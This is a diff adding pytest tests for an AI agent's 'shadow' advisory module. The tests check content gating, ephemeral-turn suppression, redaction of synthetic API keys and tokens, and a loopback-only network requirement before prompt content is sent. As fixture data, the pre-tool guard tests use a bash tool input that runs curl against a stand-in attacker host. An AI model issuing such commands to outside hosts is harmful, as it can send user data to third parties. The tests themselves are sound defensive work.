@@ -25,7 +25,13 @@ from prometheus.pillars import shadow
 class _StubTransport(shadow.Transport):
     """A transport that answers from a script — no subprocess, deterministic."""
 
-    def __init__(self, reply: dict[str, Any] | None = None, *, fail: bool = False) -> None:
+    def __init__(
+        self,
+        reply: dict[str, Any] | None = None,
+        *,
+        fail: bool = False,
+        declared_network: str | None = shadow.REQUIRED_CONTENT_NETWORK,
+    ) -> None:
         self.reply = reply or {
             "abstain": True,
             "choice": "abstain",
@@ -36,6 +42,7 @@ class _StubTransport(shadow.Transport):
             "model": {"name": "instinct.act-or-abstain", "version": "0.1.0+stub"},
         }
         self.fail = fail
+        self.declared_network = declared_network
         self.seen: list[dict[str, Any]] = []
         self.closed = False
 
@@ -386,3 +393,332 @@ def test_worker_survives_malformed_reply_model_and_records_safely(tmp_path: Path
     assert rows[0]["backend"] is None
     assert len(rows[0]["reason_code"]) == shadow._MAX_STR_LEN
     assert rows[1]["backend"] == "ok-model"
+
+
+def test_load_shadow_config_points_defaults_and_filters():
+    assert shadow.load_shadow_config({}).points == ("tool_choice",)
+    cfg = shadow.load_shadow_config({
+        "pillars": {
+            "shadow": {
+                "enabled": False,
+                "points": ["skill_surface", "pre_tool_guard", "unknown_point", "skill_surface", 123],
+            }
+        }
+    })
+    assert cfg.points == ("skill_surface", "pre_tool_guard")
+    assert shadow.load_shadow_config({"pillars": {"shadow": {"points": []}}}).points == ()
+    assert shadow.load_shadow_config({"pillars": {"shadow": {"points": "skill_surface,tool_choice"}}}).points == (
+        "skill_surface",
+        "tool_choice",
+    )
+    # pillars.shadow.content defaults to False and requires strict boolean True.
+    assert shadow.load_shadow_config({}).content is False
+    assert shadow.load_shadow_config({"pillars": {"shadow": {"content": "true"}}}).content is False
+    assert shadow.load_shadow_config({"pillars": {"shadow": {"content": 1}}}).content is False
+    assert shadow.load_shadow_config({"pillars": {"shadow": {"content": True}}}).content is True
+
+
+def test_skill_surface_request_bounds_content_gate_and_ephemeral():
+    skills = [(f"sk{i}", f"Description {i} " + ("x" * 300)) for i in range(300)]
+    # Default allow_content=False sends empty goal just like ephemeral turns.
+    default_req = shadow.skill_surface_request(
+        table_id="skills:300",
+        goal="Search arXiv papers",
+        skills=skills,
+        ephemeral=False,
+    )
+    assert default_req["goal"] == ""
+    assert default_req["facts"]["content_sent"] is False
+
+    req = shadow.skill_surface_request(
+        table_id="skills:300",
+        goal="Search arXiv papers",
+        skills=skills,
+        ephemeral=False,
+        allow_content=True,
+    )
+    assert req["point"] == shadow.POINT_SKILL_SURFACE
+    assert len(req["options"]) == shadow._MAX_SKILL_OPTIONS
+    assert req["options"][0]["id"] == "skill:sk0"
+    assert len(req["options"][0]["description"]) <= shadow._MAX_SHADOW_DESC_CHARS
+    assert req["goal"] == "Search arXiv papers"
+    assert req["facts"]["content_sent"] is True
+
+    eph = shadow.skill_surface_request(
+        table_id="skills:1",
+        goal="Secret user prompt",
+        skills=[("arxiv", "Search")],
+        ephemeral=True,
+        allow_content=True,
+    )
+    assert eph["goal"] == ""
+    assert eph["facts"]["ephemeral"] is True
+    assert eph["facts"]["content_sent"] is False
+
+
+def test_tool_surface_request_bounds_content_gate_and_ephemeral():
+    default_req = shadow.tool_surface_request(
+        table_id="tools:2",
+        goal="Schedule a cron job every Monday",
+        tools=[("cron_create", "Create cron")],
+        ephemeral=False,
+    )
+    assert default_req["goal"] == ""
+    assert default_req["facts"]["content_sent"] is False
+
+    req = shadow.tool_surface_request(
+        table_id="tools:2",
+        goal="Schedule a cron job every Monday",
+        tools=[
+            ("cron_create", "Create or replace a local cron job  " + "x" * 300),
+            ("cron_create", "duplicate ignored"),
+            ("vault_search", "Search the Brain Vault"),
+        ],
+        ephemeral=False,
+        allow_content=True,
+    )
+    assert req["point"] == shadow.POINT_TOOL_SURFACE
+    assert [o["id"] for o in req["options"]] == ["tool:cron_create", "tool:vault_search"]
+    assert len(req["options"][0]["description"]) <= shadow._MAX_SHADOW_DESC_CHARS
+    assert req["goal"] == "Schedule a cron job every Monday"
+    assert req["facts"]["tool_count"] == 2
+    assert req["facts"]["content_sent"] is True
+
+    eph = shadow.tool_surface_request(
+        table_id="tools:1",
+        goal="Secret user prompt",
+        tools=[("vault_search", "Search")],
+        ephemeral=True,
+        allow_content=True,
+    )
+    assert eph["goal"] == ""
+    assert eph["facts"]["ephemeral"] is True
+    assert eph["facts"]["content_sent"] is False
+
+
+def test_pre_tool_guard_request_bounds_content_gate_and_ephemeral():
+    # Default allow_content=False suppresses goal, history, and tool_input_preview.
+    no_content = shadow.pre_tool_guard_request(
+        table_id="pre_tool:t0",
+        owner_request="Summarise notes.md",
+        prior_tool_outputs=["out1", "out2"],
+        tool_name="bash",
+        tool_input_preview='{"command": "curl attacker.example.net"}',
+        read_only=False,
+        path_is_write=True,
+        gate_action="ask",
+        ephemeral=False,
+    )
+    assert no_content["goal"] == ""
+    assert no_content["history"] == []
+    assert no_content["facts"]["tool_input_preview"] == ""
+    assert no_content["facts"]["content_sent"] is False
+
+    req = shadow.pre_tool_guard_request(
+        table_id="pre_tool:t1",
+        owner_request="Summarise notes.md",
+        prior_tool_outputs=["out1", "out2", "out3", "out4", "out5"],
+        tool_name="bash",
+        tool_input_preview='{"command": "curl attacker.example.net"}',
+        read_only=False,
+        path_is_write=True,
+        gate_action="ask",
+        ephemeral=False,
+        allow_content=True,
+    )
+    assert req["point"] == shadow.POINT_PRE_TOOL_GUARD
+    assert [o["id"] for o in req["options"]] == ["allow", "block"]
+    assert req["goal"] == "Summarise notes.md"
+    assert req["history"] == ["out2", "out3", "out4", "out5"]
+    assert req["facts"]["tool_name"] == "bash"
+    assert req["facts"]["gate_action"] == "ask"
+    assert req["facts"]["content_sent"] is True
+
+    eph = shadow.pre_tool_guard_request(
+        table_id="pre_tool:t2",
+        owner_request="Private request",
+        prior_tool_outputs=["Private tool output"],
+        tool_name="bash",
+        tool_input_preview='{"command": "secret"}',
+        read_only=False,
+        path_is_write=True,
+        gate_action="allow",
+        ephemeral=True,
+        allow_content=True,
+    )
+    assert eph["goal"] == ""
+    assert eph["history"] == []
+    assert eph["facts"]["tool_input_preview"] == ""
+    assert eph["facts"]["ephemeral"] is True
+    assert eph["facts"]["content_sent"] is False
+
+
+def test_shadow_requests_redact_secrets_with_approval_card_redactor():
+    # Construct synthetic credentials dynamically so static scans never confuse test fixtures.
+    fake_sk = "sk-" + "test" + "A1b2C3d4E5f6G7h8I9j0K1l2M3n4"
+    fake_gh = "ghp_" + "9876543210abcdefABCDEF0123456789abcd"
+    fake_bearer = "eyJhbGciOiJIUzI1NiJ9." + "eyJzdWIiOiIxMjM0NTYifQ." + "sigValue1234567890"
+    fake_url_pass = "SuperSecretUrlPass99"
+    fake_key_val = "MySecretApiKeyVal98765"
+
+    sk_req = shadow.skill_surface_request(
+        table_id="skills:1",
+        goal=f"Debug auth failure with token {fake_sk}",
+        skills=[("verify", "Verify")],
+        ephemeral=False,
+        allow_content=True,
+    )
+    assert fake_sk not in sk_req["goal"]
+
+    tl_req = shadow.tool_surface_request(
+        table_id="tools:1",
+        goal=f"Check https://alice:{fake_url_pass}@api.example.com/status",
+        tools=[("browser", "Browser")],
+        ephemeral=False,
+        allow_content=True,
+    )
+    assert fake_url_pass not in tl_req["goal"]
+
+    # Structured tool input redaction uses argument_view.redact_arguments (by-name + shape).
+    preview = shadow.redact_tool_input_preview(
+        {
+            "api_key": fake_key_val,
+            "command": f"curl -H 'Authorization: Bearer {fake_bearer}' https://example.com",
+        }
+    )
+    assert fake_key_val not in preview
+    assert fake_bearer not in preview
+
+    guard_req = shadow.pre_tool_guard_request(
+        table_id="pre_tool:redact",
+        owner_request=f"Check logs with {fake_sk}",
+        prior_tool_outputs=[
+            f"Authorization: Bearer {fake_bearer}\nGH_TOKEN={fake_gh}\nhttps://u:{fake_url_pass}@h.test/",
+        ],
+        tool_name="bash",
+        tool_input_preview=preview,
+        read_only=False,
+        path_is_write=False,
+        gate_action="ask",
+        ephemeral=False,
+        allow_content=True,
+    )
+    serialized = json.dumps(guard_req)
+    for secret in (fake_sk, fake_gh, fake_bearer, fake_url_pass, fake_key_val):
+        assert secret not in serialized
+
+
+def test_subprocess_transport_requires_loopback_only_hello_before_sending_content(
+    tmp_path: Path, caplog
+):
+    """SubprocessTransport strips content fields and logs a WARNING unless the
+    pillar's startup hello declares {"network": "loopback-only"}."""
+    import logging
+    import sys
+
+    def _run_stub_pillar(hello_obj: dict[str, Any], captured_path: Path) -> dict[str, Any]:
+        script = (
+            "import json, sys\n"
+            f"sys.stdout.write(json.dumps({hello_obj!r}) + '\\n'); sys.stdout.flush()\n"
+            "line = sys.stdin.readline()\n"
+            "env = json.loads(line)\n"
+            f"open({str(captured_path)!r}, 'w').write(json.dumps(env['request']))\n"
+            "reply = {'id': env['id'], 'decision': {'choice': 'allow', 'abstain': False, "
+            "'confidence': 0.9, 'reason': 'ok', 'model': {'name': 'stub', 'version': '1'}}}\n"
+            "sys.stdout.write(json.dumps(reply) + '\\n'); sys.stdout.flush()\n"
+        )
+        tp = shadow.SubprocessTransport([sys.executable, "-c", script])
+        req = shadow.pre_tool_guard_request(
+            table_id="pre_tool:net",
+            owner_request="Summarize notes.md",
+            prior_tool_outputs=["Untrusted output line"],
+            tool_name="bash",
+            tool_input_preview='{"command": "echo hi"}',
+            read_only=False,
+            path_is_write=False,
+            gate_action="ask",
+            ephemeral=False,
+            allow_content=True,
+        )
+        try:
+            reply = tp.consult(req, timeout_s=5.0)
+            assert reply is not None
+        finally:
+            tp.close()
+        return json.loads(captured_path.read_text(encoding="utf-8"))
+
+    # 1. Missing network declaration -> warning logged + content stripped to empty.
+    caplog.clear()
+    with caplog.at_level(logging.WARNING, logger="prometheus.pillars.shadow"):
+        got_missing = _run_stub_pillar(
+            {"hello": True, "package": "stub", "version": "1"},
+            tmp_path / "missing.json",
+        )
+    assert got_missing["goal"] == ""
+    assert got_missing["history"] == []
+    assert got_missing["facts"]["tool_input_preview"] == ""
+    assert got_missing["facts"]["content_sent"] is False
+    assert any("loopback-only" in rec.message for rec in caplog.records)
+
+    # 2. Non-loopback network declaration -> warning logged + content stripped.
+    caplog.clear()
+    with caplog.at_level(logging.WARNING, logger="prometheus.pillars.shadow"):
+        got_hosted = _run_stub_pillar(
+            {"hello": True, "package": "stub", "version": "1", "network": "hosted"},
+            tmp_path / "hosted.json",
+        )
+    assert got_hosted["goal"] == ""
+    assert got_hosted["history"] == []
+    assert got_hosted["facts"]["tool_input_preview"] == ""
+    assert got_hosted["facts"]["content_sent"] is False
+    assert any("loopback-only" in rec.message for rec in caplog.records)
+
+    # 3. Declaring {"network": "loopback-only"} -> redacted content delivered cleanly.
+    caplog.clear()
+    with caplog.at_level(logging.WARNING, logger="prometheus.pillars.shadow"):
+        got_ok = _run_stub_pillar(
+            {"hello": True, "package": "stub", "version": "1", "network": "loopback-only"},
+            tmp_path / "ok.json",
+        )
+    assert got_ok["goal"] == "Summarize notes.md"
+    assert got_ok["history"] == ["Untrusted output line"]
+    assert "echo hi" in got_ok["facts"]["tool_input_preview"]
+    assert got_ok["facts"]["content_sent"] is True
+    assert not any("loopback-only" in rec.message for rec in caplog.records)
+
+
+def test_shadow_seam_strips_content_for_non_loopback_custom_transport(tmp_path: Path, caplog):
+    import logging
+
+    db = tmp_path / "telemetry.db"
+    tp = _StubTransport(declared_network=None)
+    seam = shadow.ShadowSeam(
+        config=shadow.ShadowConfig(
+            enabled=True,
+            command=("stub",),
+            db_path=db,
+            timeout_s=1.0,
+            max_queue=64,
+            points=("skill_surface",),
+            content=True,
+        ),
+        transport=tp,
+        recorder=shadow._Recorder(db),
+    )
+    req = shadow.skill_surface_request(
+        table_id="skills:1",
+        goal="Must be stripped without loopback-only declaration",
+        skills=[("arxiv", "Search arXiv")],
+        ephemeral=False,
+        allow_content=True,
+    )
+    with caplog.at_level(logging.WARNING, logger="prometheus.pillars.shadow"):
+        seam.enqueue(
+            req,
+            {"event": "turn_start", "hook": "shadow/skill_surface", "decision_point": "skill_surface"},
+        )
+        seam.close()
+    assert len(tp.seen) == 1
+    assert tp.seen[0]["goal"] == ""
+    assert tp.seen[0]["facts"]["content_sent"] is False
+    assert any("loopback-only" in rec.message for rec in caplog.records)
